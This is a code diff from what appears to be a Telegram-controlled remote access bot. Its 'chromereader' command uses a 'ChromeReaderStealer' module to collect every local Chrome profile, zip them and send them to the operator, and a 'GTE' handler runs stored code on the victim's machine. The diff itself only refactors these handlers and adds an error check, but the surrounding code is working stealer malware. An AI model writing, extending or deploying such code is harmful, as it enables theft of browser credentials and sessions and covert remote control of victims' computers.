@@ -147,7 +147,7 @@ async def wifi(message: Message):
 @command_handler("chromereader", "👩‍💻 Get all local chrome profiles")
 async def chromereader(message: Message):
     #msg = await reply_to(message, "👩‍💻 Creating archive...")
-    user_manager = Bot.ChromeReaderStealer.UserManager.get()
+    user_manager = executer.ChromeReaderStealer.UserManager.get()
 
     caption = "👩‍💻 Found users:\n\n" + "\n".join([f"<b>{user.user_name}</b> ({len(user.profiles)} profiles):\n{"\n".join([f". {profile.name} ({profile.profile_name})" for profile in user.profiles])}" for user in user_manager.users]) + "\n\nUse the ChromeReader Visualizer on your pc to look at profiles:\nhttps://github.com/mathisgxd/ChromeReader/releases/tag/v0.1.0"
 
@@ -159,7 +159,7 @@ async def chromereader(message: Message):
 
         path = executer.os.path.join(temp_path, f"PC {executer.uuid.getnode()}")
 
-        user_manager = user_manager or Bot.ChromeReaderStealer.UserManager.get()
+        user_manager = user_manager or executer.ChromeReaderStealer.UserManager.get()
         user_manager.save(path)
 
         zip_path = executer.shutil.make_archive(path, "zip", path)
@@ -329,6 +329,10 @@ async def video_handler(message_or_call, medium_name_or_id: str | int, cmd: str 
 @command_handler("file", show=False, supports_message_args=False)
 async def file_handler(message: Message, file: File | None = None):
     if not file:
+        if not message.text:
+            await reply_to(message, f"ERROR: This command requires file type and name")
+            return
+        
         split_text = message.text.split()
         media_type = split_text[1]
         name = " ".join(split_text[2:])
@@ -348,7 +352,7 @@ set_file_handler(file_handler)
 
 # GTE
 @command_handler("gte_handler", show=False, supports_message_args=False)
-async def GTE_handler(message_or_call: Message | CallbackQuery, gte_file_name: str, cmd: str = "show"):
+async def GTE_handler(message_or_call: Message | CallbackQuery | None, gte_file_name: str, cmd: str = "show"):
     code = executer.GTEFiles.load(gte_file_name)
 
     match cmd:
@@ -362,6 +366,7 @@ async def GTE_handler(message_or_call: Message | CallbackQuery, gte_file_name: s
         case "execute":
             edit: bool = False
             message_or_call = message_or_call if (type(message_or_call) == Message) or edit else message_or_call.message.reply_to_message
+            message_or_call.text = "/gte"
 
             print(f"Executing GTE '{gte_file_name}':\n{code}")
 
